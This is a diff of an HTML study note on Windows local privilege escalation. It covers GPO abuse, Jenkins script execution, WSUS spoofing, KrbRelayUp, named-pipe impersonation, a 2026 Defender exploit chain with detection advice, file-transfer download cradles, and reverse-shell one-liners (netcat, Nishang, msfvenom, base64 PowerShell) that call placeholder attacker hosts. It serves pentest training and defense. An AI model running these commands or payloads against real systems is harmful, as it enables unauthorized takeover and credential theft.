 <p class="k k-lab"><strong>Worked example:</strong> <code>systeminfo &gt; sysinfo.txt</code> on the server → on your machine: <code>wes.py sysinfo.txt -i &quot;Elevation of Privilege&quot; --exploits-only</code> → a CVE in a component that was not updated → we tried the exploit on a VM with the same build → it worked → we used it on the target <strong>as a last resort</strong> after finding no misconfiguration.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s123"><span class="num">16.</span> GPO Abuse (Local Admin through a GPO) <a class="anchor" href="#Windows-Local-PrivEsc-s123" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s124"><span class="num">16.</span> GPO Abuse (Local Admin through a GPO) <a class="anchor" href="#Windows-Local-PrivEsc-s124" aria-label="Link to this section">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/FSecureLABS/SharpGPOAbuse"><svg aria-hidden="true"><use href="#i-git"/></svg>FSecureLABS/SharpGPOAbuse</a>
 <a class="tool" dir="ltr" href="https://github.com/synacktiv/GPOddity"><svg aria-hidden="true"><use href="#i-git"/></svg>synacktiv/GPOddity</a></p>
 <figure><img src="../images/diag-lpe-gpo-local.png" alt="GPO abuse → local admin" width="1500" height="551" loading="lazy" decoding="async"><figcaption>(1) Write on a GPO linked to the machine → SharpGPOAbuse (<code>--AddLocalAdmin</code> or an immediate task) → (2-3) at the next refresh (about 90 minutes, or <code>gpupdate /force</code>) the Group Policy client applies it as SYSTEM → (4) you are local admin.</figcaption></figure>
@@ -1335,7 +1390,7 @@ gpupdate /force</code></pre></div>
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> BloodHound: the <code>IT-Support</code> group (which we are in) has <strong>GenericWrite</strong> on the <code>Workstations-Policy</code> GPO linked to the workstations OU → <code>SharpGPOAbuse.exe --AddLocalAdmin --UserAccount student1 --GPOName &quot;Workstations-Policy&quot;</code> → <code>gpupdate /force</code> (or wait) → <code>student1</code> is local admin on every workstation → remove the change afterwards. (More details in the AD-Privilege-Escalation note, GPO section.)</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s124">Feature Abuse – Jenkins (Enterprise Applications) <a class="anchor" href="#Windows-Local-PrivEsc-s124" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s125">Feature Abuse – Jenkins (Enterprise Applications) <a class="anchor" href="#Windows-Local-PrivEsc-s125" aria-label="Link to this section">#</a></h2>
 <p class="k k-note"><strong>The idea:</strong> Many enterprise programs (CI/CD, monitoring, management) need <strong>Administrator / SYSTEM</strong> rights on Windows and were not designed with security in mind. <strong>Feature abuse</strong> = using a <strong>legitimate</strong> feature of the program to run commands. There is no vulnerability and no patch, so the blue team rarely focuses on it.</p>
 <p><strong>Two ways to run commands on the Jenkins Master:</strong></p>
 <div class="table" tabindex="0"><table><thead><tr>
@@ -1357,7 +1412,7 @@ def proc = '[INSERT COMMAND]'.execute()
 proc.consumeProcessOutput(sout, serr)
 proc.waitForOrKill(1000)
 println &quot;out&gt; $sout err&gt; $serr&quot;</code></pre></div>
-<h2 id="Windows-Local-PrivEsc-s125">WSUS over HTTP <a class="anchor" href="#Windows-Local-PrivEsc-s125" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s126">WSUS over HTTP <a class="anchor" href="#Windows-Local-PrivEsc-s126" aria-label="Link to this section">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/GoSecure/pywsus"><svg aria-hidden="true"><use href="#i-git"/></svg>GoSecure/pywsus</a></p>
 <figure><img src="../images/diag-lpe-wsus.png" alt="WSUS over HTTP" width="1500" height="616" loading="lazy" decoding="async"><figcaption>(1) <code>WUServer</code> over <strong>http</strong> → (2) the update check passes through you (proxy, ARP or WPAD) → (3) a fake &quot;update&quot; = a Microsoft-signed binary (PsExec) with your arguments → (4) the machine installs it as SYSTEM.</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate /v WUServer
@@ -1366,7 +1421,7 @@ reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServ
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> <code>reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate /v WUServer</code> → <code>http://wsus.corp.local:8530</code> → from a machine on the same segment: ARP spoofing + <code>pywsus.py -H &lt;attacker IP&gt; -p 8530 -e PsExec64.exe -c &#39;-accepteula -s cmd.exe /c &quot;net localgroup administrators corp\student1 /add&quot;&#39;</code> → the machine checked for updates → it ran the &quot;update&quot; as SYSTEM.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s126">KrbRelayUp (Domain-joined) <a class="anchor" href="#Windows-Local-PrivEsc-s126" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s127">KrbRelayUp (Domain-joined) <a class="anchor" href="#Windows-Local-PrivEsc-s127" aria-label="Link to this section">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/Dec0ne/KrbRelayUp"><svg aria-hidden="true"><use href="#i-git"/></svg>Dec0ne/KrbRelayUp</a></p>
 <figure><img src="../images/diag-lpe-krbrelayup.png" alt="KrbRelayUp" width="1500" height="606" loading="lazy" decoding="async"><figcaption>(1) a new machine account (MAQ) → (2) a COM trigger makes <code>HOST$</code> do Kerberos auth to a local listener → (3) relay to LDAP → RBCD on <code>HOST$</code> → (4) S4U as Administrator → (5) SCM → a service as SYSTEM. Requires that <strong>LDAP signing is not enforced</strong>.</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">1) Relay: creates a new machine account and configures RBCD on the current machine</bdi></span>
@@ -1384,7 +1439,7 @@ reg query HKLM\Software\Policies\Microsoft\Windows\WindowsUpdate\AU /v UseWUServ
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> an ordinary domain user on <code>WS01</code>, a DC that does not enforce LDAP signing, and MachineAccountQuota = 10 → <code>KrbRelayUp.exe relay ... -CreateNewComputerAccount -ComputerName evil$</code> → <code>KrbRelayUp.exe spawn -m rbcd ... -cn evil$</code> (the commands above) → cmd as <strong>SYSTEM</strong> on <code>WS01</code> → afterwards remove the RBCD from <code>WS01$</code> and report <code>evil$</code>. The same RBCD idea as in the <strong>AD-Kerberos-Delegation</strong> note.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s127">Named Pipe Client Impersonation <a class="anchor" href="#Windows-Local-PrivEsc-s127" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s128">Named Pipe Client Impersonation <a class="anchor" href="#Windows-Local-PrivEsc-s128" aria-label="Link to this section">#</a></h2>
 <figure><img src="../images/diag-lpe-named-pipe.png" alt="Named pipe impersonation" width="1500" height="585" loading="lazy" decoding="async"><figcaption>(1) a process with <strong>SeImpersonate</strong> creates a named pipe → (2) it tricks / forces a component running as SYSTEM to connect to it (RPC, DCOM, Spooler, EFS) → (3-4) <code>ImpersonateNamedPipeClient</code> → the SYSTEM token → (5) a new process as SYSTEM. This is the idea behind <strong>all the Potatoes</strong>.</figcaption></figure>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>[System.IO.Directory]::GetFiles(&quot;\\.\pipe\&quot;)                <span class="c"> # <bdi dir="ltr">all existing named pipes</bdi></span>
 Get-ChildItem \\.\pipe\
@@ -1394,7 +1449,7 @@ Get-ChildItem \\.\pipe\
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> <code>xp_cmdshell</code> on a SQL Server running as <code>NT Service\MSSQLSERVER</code> → <code>whoami /priv</code> → SeImpersonate → <code>PrintSpoofer64.exe -c &quot;cmd /c whoami &gt; C:\Temp\o.txt&quot;</code> → <code>nt authority\system</code>. PrintSpoofer creates a pipe of the form <code>\\.\pipe\&lt;random&gt;\pipe\spoolss</code> and makes the Spooler (SYSTEM) connect to it → exactly what the drawing shows.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s128">CVE-2019-1388 (Certificate Dialog) <a class="anchor" href="#Windows-Local-PrivEsc-s128" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s129">CVE-2019-1388 (Certificate Dialog) <a class="anchor" href="#Windows-Local-PrivEsc-s129" aria-label="Link to this section">#</a></h2>
 <p class="k k-note"><strong>The idea:</strong> From Windows 7 to Windows 10 1809 / Server 2019 without the November 2019 patch, the UAC window shows the program&#39;s certificate details, and an &quot;Issued by&quot; link there opens <strong>a browser running as SYSTEM</strong>.</p>
 <figure><img src="../images/diag-lpe-cve-2019-1388.png" alt="CVE-2019-1388" width="1500" height="585" loading="lazy" decoding="async"><figcaption>(1-2) a UAC prompt for <code>hhupd.exe</code> → certificate details → the &quot;Issued by&quot; link → (3) the browser opens as a child of <code>consent.exe</code> = <strong>SYSTEM</strong> → (4) Save As → <code>cmd.exe</code> → (5) cmd as SYSTEM. Needs a GUI and an unpatched machine.</figcaption></figure>
 <p class="k k-note"><strong>Steps (needs a GUI):</strong></p>
@@ -1404,7 +1459,7 @@ Get-ChildItem \\.\pipe\
 <li>Click the link in <strong>Issued by</strong> → the browser opens as SYSTEM. Close the UAC window.</li>
 <li>In the browser: <strong>Save As</strong> (<code>Ctrl + S</code>) → type <code>C:\Windows\System32\cmd.exe</code> in the address bar and press Enter → cmd as SYSTEM.</li>
 </ol>
-<h2 id="Windows-Local-PrivEsc-s129">Arbitrary File Delete / Move → SYSTEM <a class="anchor" href="#Windows-Local-PrivEsc-s129" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s130">Arbitrary File Delete / Move → SYSTEM <a class="anchor" href="#Windows-Local-PrivEsc-s130" aria-label="Link to this section">#</a></h2>
 <p class="k k-note"><strong>The idea:</strong> Many vulnerabilities in programs (antivirus, updaters, installers) only let you make a privileged process <strong>delete</strong> or <strong>move</strong> a file/folder of your choice (usually through <strong>symlinks / junctions</strong>). That alone is not a shell, but it can be turned into SYSTEM:</p>
 <ul>
 <li><strong>Config.msi rollback:</strong> when Windows Installer installs an MSI, it creates a <code>C:\Config.msi</code> folder with rollback scripts. If you can <strong>delete</strong> that folder at the right moment and recreate it with your own rollback script, the installer runs it as SYSTEM during the rollback.</li>
@@ -1412,14 +1467,14 @@ Get-ChildItem \\.\pipe\
 </ul>
 <p class="k k-note">This is an advanced technique used to exploit specific CVEs, not a misconfiguration you find through enumeration.</p>
 <figure><img src="../images/diag-lpe-file-delete.png" alt="Arbitrary file delete → SYSTEM" width="1500" height="627" loading="lazy" decoding="async"><figcaption>(1) an MSI install creates <code>C:\Config.msi</code> → (2) the vulnerability makes a privileged process <strong>delete it</strong> → (3) you create it with a weak ACL and add rollback files → (4-5) the Installer rolls back using your files as SYSTEM → code execution.</figcaption></figure>
-<h2 id="Windows-Local-PrivEsc-s130">ShieldBreak – exploiting Microsoft Defender itself (2026) <a class="anchor" href="#Windows-Local-PrivEsc-s130" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s131">ShieldBreak – exploiting Microsoft Defender itself (2026) <a class="anchor" href="#Windows-Local-PrivEsc-s131" aria-label="Link to this section">#</a></h2>
 <blockquote>
 <p class="k k-tip"><strong>CVE-2026-69414</strong> (CVSS 7.8): its PoC was published on 12 August 2026 by the researcher <strong>Nightmare Eclipse / Chaotic Eclipse</strong>. It works on <strong>Windows 11 25H2</strong> and <strong>Windows Server 2025</strong> (the researcher says Windows 10 is affected too but untested). It goes from <strong>an ordinary user to SYSTEM</strong>, and requires Defender to be <strong>running</strong>.</p>
 <p class="k k-warn">The PoC is not included here. This note explains the idea, the techniques it uses, and how to detect it. Patch status: Microsoft said it is &quot;working on an update&quot;, and Tom&#39;s Hardware&#39;s test on a fully updated Windows 11 machine did not succeed, so it has probably been closed. Check the <strong>CVE-2026-69414</strong> page on MSRC.</p>
 </blockquote>
-<h3 id="Windows-Local-PrivEsc-s131">The basic idea <a class="anchor" href="#Windows-Local-PrivEsc-s131" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s132">The basic idea <a class="anchor" href="#Windows-Local-PrivEsc-s132" aria-label="Link to this section">#</a></h3>
 <p><strong>Defender runs as SYSTEM</strong> and performs file operations (scan, quarantine, remediation, cloud hydration). If an ordinary user can control <strong>the file Defender writes or the place it writes to</strong>, they can make Defender write a malicious file to a protected location such as <code>System32</code>. So the antivirus itself becomes a tool for writing with SYSTEM privileges.</p>
-<h3 id="Windows-Local-PrivEsc-s132">The exploitation chain <a class="anchor" href="#Windows-Local-PrivEsc-s132" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s133">The exploitation chain <a class="anchor" href="#Windows-Local-PrivEsc-s133" aria-label="Link to this section">#</a></h3>
 <figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
     A[&quot;1. EICAR file&lt;br/&gt;forces Defender to scan and remediate&quot;] --&gt; B[&quot;2. Object Manager Symlinks&lt;br/&gt;redirect the scan path to System32&quot;]
     B --&gt; C[&quot;3. Cloud Filter API (cfapi) callback&lt;br/&gt;changes the file content during the cloud-hydration scan&quot;]
@@ -1428,21 +1483,21 @@ Get-ChildItem \\.\pipe\
     E --&gt; F[&quot;6. Scheduled Task QueueReporting&lt;br/&gt;runs wermgr.exe -upload with highest privileges&quot;]
     F --&gt; G[&quot;7. wer.dll loads phoneinfo.dll&lt;br/&gt;(Phantom DLL)&quot;]
     G --&gt; H[&quot;conhost.exe as NT AUTHORITY\SYSTEM&quot;]</pre></figure>
-<h3 id="Windows-Local-PrivEsc-s133">The techniques it combines (each one is worth understanding on its own) <a class="anchor" href="#Windows-Local-PrivEsc-s133" aria-label="Link to this section">#</a></h3>
-<h4 id="Windows-Local-PrivEsc-s134">1) Bait File (EICAR) <a class="anchor" href="#Windows-Local-PrivEsc-s134" aria-label="Link to this section">#</a></h4>
+<h3 id="Windows-Local-PrivEsc-s134">The techniques it combines (each one is worth understanding on its own) <a class="anchor" href="#Windows-Local-PrivEsc-s134" aria-label="Link to this section">#</a></h3>
+<h4 id="Windows-Local-PrivEsc-s135">1) Bait File (EICAR) <a class="anchor" href="#Windows-Local-PrivEsc-s135" aria-label="Link to this section">#</a></h4>
 <p class="k k-note"><strong>EICAR</strong> is an agreed test string that every antivirus treats as &quot;malware&quot;. It is used here as bait: you put it in a file to force Defender <strong>to deal with that file</strong> (scan and remediation) at the moment you choose. The same bait was used in RoguePlanet.</p>
-<h4 id="Windows-Local-PrivEsc-s135">2) Object Manager Symbolic Links <a class="anchor" href="#Windows-Local-PrivEsc-s135" aria-label="Link to this section">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s136">2) Object Manager Symbolic Links <a class="anchor" href="#Windows-Local-PrivEsc-s136" aria-label="Link to this section">#</a></h4>
 <p class="k k-note">Windows has an <strong>Object Manager</strong> (an internal namespace such as <code>\??\</code>, <code>\Device\</code> and <code>\RPC Control\</code>). Any user can create <strong>symbolic links</strong> in certain parts of this namespace. Combined with a <strong>junction</strong> on a folder, they make a normal-looking path (<code>C:\Users\me\folder\file</code>) actually resolve to another path (<code>C:\Windows\System32\...</code>). So the privileged process (Defender) <strong>believes it is handling your file</strong> while it is actually handling a file in System32. (This is the same basis as the Arbitrary File Delete / Move section above.)</p>
 <p>🔧 James Forshaw&#39;s tools (<code>CreateSymlink</code> and <code>CreateMountPoint</code> in <strong>symboliclink-testing-tools</strong>) are the reference for understanding this idea.</p>
-<h4 id="Windows-Local-PrivEsc-s136">3) Cloud Filter API (cfapi) – Cloud Hydration <a class="anchor" href="#Windows-Local-PrivEsc-s136" aria-label="Link to this section">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s137">3) Cloud Filter API (cfapi) – Cloud Hydration <a class="anchor" href="#Windows-Local-PrivEsc-s137" aria-label="Link to this section">#</a></h4>
 <p class="k k-note">The <strong>Cloud Filter API</strong> is what makes OneDrive &quot;Files On-Demand&quot; work: the file appears on disk as an (empty) <strong>placeholder</strong>, and when someone opens it the <strong>sync provider</strong> receives a <strong>callback</strong> and fetches the content (&quot;hydration&quot;). Any user can register as a <strong>sync root provider</strong> on a folder they own.</p>
 <p class="k k-target">ShieldBreak registers its own callback, so when Defender scans the file and requests its content, <strong>the user decides what that content is and when it changes</strong>: they give Defender one content first and swap it afterwards.</p>
-<h4 id="Windows-Local-PrivEsc-s137">4) CLFS (Common Log File System) <a class="anchor" href="#Windows-Local-PrivEsc-s137" aria-label="Link to this section">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s138">4) CLFS (Common Log File System) <a class="anchor" href="#Windows-Local-PrivEsc-s138" aria-label="Link to this section">#</a></h4>
 <p class="k k-note"><strong>CLFS</strong> is a logging system inside the Windows kernel (<code>.blf</code> files), historically known for many privesc vulnerabilities. Here it is used as part of the <strong>file swapping</strong> during the scan, so that the file Defender finally writes is the malicious DLL.</p>
-<h4 id="Windows-Local-PrivEsc-s138">5) Phantom DLL Hijacking through a Scheduled Task <a class="anchor" href="#Windows-Local-PrivEsc-s138" aria-label="Link to this section">#</a></h4>
+<h4 id="Windows-Local-PrivEsc-s139">5) Phantom DLL Hijacking through a Scheduled Task <a class="anchor" href="#Windows-Local-PrivEsc-s139" aria-label="Link to this section">#</a></h4>
 <p class="k k-note"><code>wer.dll</code> (the Windows Error Reporting library) contains code that <strong>tries to load <code>phoneinfo.dll</code></strong> from System32, a file that <strong>does not exist by default</strong> in Windows (<strong>Phantom DLL</strong>). The <strong>QueueReporting</strong> scheduled task runs <code>wermgr.exe -upload</code> with &quot;Run with highest privileges&quot;. So once <code>phoneinfo.dll</code> exists, any run of this task loads it <strong>as SYSTEM</strong>.</p>
 <p class="k k-target">This is an excellent example for the <strong>DLL Hijacking (Phantom DLL)</strong> section: loading is not the hard part, <strong>writing to System32</strong> is, and that is exactly what ShieldBreak solves by exploiting Defender. (The same phantom DLL can be used after any primitive that gives you a write in System32, such as SeManageVolume or SeRestore.)</p>
-<h3 id="Windows-Local-PrivEsc-s139">The family: other Defender and Windows vulnerabilities from the same researcher (2026) <a class="anchor" href="#Windows-Local-PrivEsc-s139" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s140">The family: other Defender and Windows vulnerabilities from the same researcher (2026) <a class="anchor" href="#Windows-Local-PrivEsc-s140" aria-label="Link to this section">#</a></h3>
 <div class="table" tabindex="0"><table><thead><tr>
 <th>Name</th>
 <th>CVE</th>
@@ -1470,7 +1525,7 @@ Get-ChildItem \\.\pipe\
 </tr>
 </tbody></table></div>
 <p class="k k-note"><strong>The lesson:</strong> any component running as SYSTEM that performs operations on files a user can control (antivirus, backup agents, updaters) is an <strong>attack surface</strong>. A patch closes only this one method, not the whole idea.</p>
-<h3 id="Windows-Local-PrivEsc-s140">Enumeration and detection (for defense and the lab) <a class="anchor" href="#Windows-Local-PrivEsc-s140" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s141">Enumeration and detection (for defense and the lab) <a class="anchor" href="#Windows-Local-PrivEsc-s141" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">the Defender version (engine / platform)</bdi></span>
 Get-MpComputerStatus | select AMEngineVersion,AMProductVersion,AntivirusEnabled,RealTimeProtectionEnabled,IsTamperProtected
 
@@ -1492,7 +1547,7 @@ Get-ChildItem &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Syn
 <li><strong>QueueReporting</strong> ran at an odd time, or <code>wermgr.exe</code> created a child process (<code>conhost.exe</code> / <code>cmd.exe</code>) as SYSTEM = suspicious.</li>
 <li>A <strong>sync root provider</strong> registered under an unknown name (not OneDrive / Dropbox / Google Drive) = suspicious.</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s141">Protection (until the patch is applied) <a class="anchor" href="#Windows-Local-PrivEsc-s141" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s142">Protection (until the patch is applied) <a class="anchor" href="#Windows-Local-PrivEsc-s142" aria-label="Link to this section">#</a></h3>
 <ul>
 <li>Apply the latest <strong>Defender platform / engine updates</strong> (Defender usually updates itself; make sure the machine receives them).</li>
 <li>Keep <strong>Tamper Protection</strong> on.</li>
@@ -1501,7 +1556,7 @@ Get-ChildItem &quot;HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Syn
 <li>EDR rules for: <code>wermgr.exe</code> or <code>conhost.exe</code> creating unexpected processes, new DLLs loaded from System32 outside update windows, changes to <code>phoneinfo.dll</code>, and unusual runs of QueueReporting.</li>
 <li>Reduce the number of accounts with local admin, and hunt through telemetry starting from 12 August 2026.</li>
 </ul>
-<h2 id="Windows-Local-PrivEsc-s142">From Admin / High to SYSTEM <a class="anchor" href="#Windows-Local-PrivEsc-s142" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s143">From Admin / High to SYSTEM <a class="anchor" href="#Windows-Local-PrivEsc-s143" aria-label="Link to this section">#</a></h2>
 <p class="tools"><a class="tool" dir="ltr" href="https://learn.microsoft.com/en-us/sysinternals/downloads/psexec">Microsoft Sysinternals PsExec</a>
 <a class="tool" dir="ltr" href="https://github.com/decoder-it/psgetsystem"><svg aria-hidden="true"><use href="#i-git"/></svg>decoder-it/psgetsystem</a></p>
 <figure><img src="../images/diag-lpe-admin-system.png" alt="From Admin to SYSTEM" width="1500" height="358" loading="lazy" decoding="async"><figcaption>From local admin (high integrity) to SYSTEM: <strong>PsExec -s</strong> (service → 7045), a <strong>scheduled task / service</strong> as SYSTEM (4698 / 7045), <strong>token theft</strong> with SeDebug, or <strong>PPID spoofing</strong>. They all work; the difference is the trace they leave.</figcaption></figure>
@@ -1527,15 +1582,15 @@ schtasks /delete /tn evil /f
 <li><strong>A new Service / Task:</strong> the same idea by hand. Services, and tasks with <code>/ru SYSTEM</code>, run as SYSTEM.</li>
 <li><strong>psgetsystem:</strong> uses SeDebugPrivilege (which an admin has) to create a new process <strong>whose parent is a process running as SYSTEM</strong> (such as <code>winlogon</code>), so it inherits its token.</li>
 </ul>
-<h3 id="Windows-Local-PrivEsc-s143">From LOCAL SERVICE / NETWORK SERVICE to Full Privileges <a class="anchor" href="#Windows-Local-PrivEsc-s143" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s144">From LOCAL SERVICE / NETWORK SERVICE to Full Privileges <a class="anchor" href="#Windows-Local-PrivEsc-s144" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/itm4n/FullPowers"><svg aria-hidden="true"><use href="#i-git"/></svg>itm4n/FullPowers</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>whoami /priv             <span class="c"> # <bdi dir="ltr">few privileges (without SeImpersonate, for example)</bdi></span>
 .\FullPowers.exe -c &quot;C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd&quot; -z</code></pre></div>
-<p class="k k-note"><strong>Explanation:</strong> If you became <code>LOCAL SERVICE</code> or <code>NETWORK SERVICE</code> but the service was created with limited privileges (without SeImpersonate), <strong>FullPowers</strong> creates a scheduled task with the same account, and the task gets <strong>all the default privileges</strong> of that account (including <strong>SeImpersonate</strong> and <strong>SeAssignPrimaryToken</strong>). Then you use a Potato → SYSTEM.</p>
+<p class="k k-note"><strong>Explanation:</strong> If you became <code>LOCAL SERVICE</code> or <code>NETWORK SERVICE</code> but the service was created with limited privileges (without SeImpersonate), <strong>FullPowers</strong> creates a scheduled task with the same account and asks for the <strong>default privileges</strong> of that account by name (including <strong>SeImpersonate</strong> and <strong>SeAssignPrimaryToken</strong>). Then you use a Potato → SYSTEM. The full steps are in the Restricted Token scenario in section 6.</p>
 <blockquote>
 <p class="k k-lab"><strong>Worked example:</strong> after a UAC bypass we have a <strong>High</strong> cmd as local admin, but <code>lsadump::secrets</code> needs SYSTEM → <code>PsExec64.exe -accepteula -s -i cmd.exe</code> → <code>whoami</code> = <code>nt authority\system</code> → <code>lsadump::secrets</code> and <code>lsadump::sam</code>. A quieter alternative: a single temporary scheduled task as SYSTEM, deleted afterwards.</p>
 </blockquote>
-<h2 id="Windows-Local-PrivEsc-s144"><span class="num">17.</span> File Transfer <a class="anchor" href="#Windows-Local-PrivEsc-s144" aria-label="Link to this section">#</a></h2>
+<h2 id="Windows-Local-PrivEsc-s145"><span class="num">17.</span> File Transfer <a class="anchor" href="#Windows-Local-PrivEsc-s145" aria-label="Link to this section">#</a></h2>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>certutil -urlcache -split -f http://&lt;IP&gt;/file.exe C:\Users\Public\file.exe
 iwr -Uri http://&lt;IP&gt;/file.exe -OutFile C:\Users\Public\file.exe
 (New-Object Net.WebClient).DownloadFile('http://&lt;IP&gt;/file.exe','C:\Users\Public\file.exe')
@@ -1550,22 +1605,22 @@ impacket-smbserver share . -smb2support</code></pre></div>
 <li><strong>SMB</strong>: you create a share on your machine with impacket and copy from it directly (or run without copying: <code>\\&lt;IP&gt;\share\file.exe</code>).</li>
 <li><code>C:\Users\Public</code> is a folder any user can write to.</li>
 </ul>
-<h2 id="Windows-Local-PrivEsc-s145"><span class="num">18.</span> Reverse Shells <a class="anchor" href="#Windows-Local-PrivEsc-s145" aria-label="Link to this section">#</a></h2>
-<h3 id="Windows-Local-PrivEsc-s146">Netcat <a class="anchor" href="#Windows-Local-PrivEsc-s146" aria-label="Link to this section">#</a></h3>
+<h2 id="Windows-Local-PrivEsc-s146"><span class="num">18.</span> Reverse Shells <a class="anchor" href="#Windows-Local-PrivEsc-s146" aria-label="Link to this section">#</a></h2>
+<h3 id="Windows-Local-PrivEsc-s147">Netcat <a class="anchor" href="#Windows-Local-PrivEsc-s147" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/int0x33/nc.exe"><svg aria-hidden="true"><use href="#i-git"/></svg>int0x33/nc.exe</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>nc -lvnp &lt;PORT&gt;                                   <span class="c"> # <bdi dir="ltr">on your machine</bdi></span></code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>iwr -Uri http://&lt;IP&gt;/nc64.exe -OutFile C:\Users\Public\nc64.exe
 C:\Users\Public\nc64.exe &lt;IP&gt; &lt;PORT&gt; -e cmd       <span class="c"> # <bdi dir="ltr">on the victim</bdi></span></code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <code>-e cmd</code> connects the input / output of <code>cmd.exe</code> to the connection, so you control the machine from the listener.</p>
-<h3 id="Windows-Local-PrivEsc-s147">Invoke-PowerShellTcp (Nishang) <a class="anchor" href="#Windows-Local-PrivEsc-s147" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s148">Invoke-PowerShellTcp (Nishang) <a class="anchor" href="#Windows-Local-PrivEsc-s148" aria-label="Link to this section">#</a></h3>
 <p class="tools"><a class="tool" dir="ltr" href="https://github.com/samratashok/nishang"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok/nishang</a></p>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>. .\Invoke-PowerShellTcp.ps1
 Invoke-PowerShellTcp -Reverse -IPAddress &lt;IP&gt; -Port &lt;PORT&gt;</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> A reverse shell in pure PowerShell without exe files.</p>
-<h3 id="Windows-Local-PrivEsc-s148">msfvenom <a class="anchor" href="#Windows-Local-PrivEsc-s148" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s149">msfvenom <a class="anchor" href="#Windows-Local-PrivEsc-s149" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>msfvenom -p windows/x64/shell_reverse_tcp LHOST=&lt;IP&gt; LPORT=&lt;PORT&gt; -f exe -o shell.exe</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> It creates an exe containing a reverse shell. <code>windows/x64/shell_reverse_tcp</code> = <strong>stageless</strong> (works with <code>nc</code>). If you use <code>shell/reverse_tcp</code> (staged), you need <code>multi/handler</code> in Metasploit.</p>
-<h3 id="Windows-Local-PrivEsc-s149">PowerShell Base64 One-liner (Python generator) <a class="anchor" href="#Windows-Local-PrivEsc-s149" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s150">PowerShell Base64 One-liner (Python generator) <a class="anchor" href="#Windows-Local-PrivEsc-s150" aria-label="Link to this section">#</a></h3>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>#!/usr/bin/env python3
 import sys
 import base64
@@ -1586,7 +1641,7 @@ if __name__ == &quot;__main__&quot;:
     main()</code></pre></div>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>python3 base64_powershell.py &lt;IP&gt; &lt;PORT&gt;</code></pre></div>
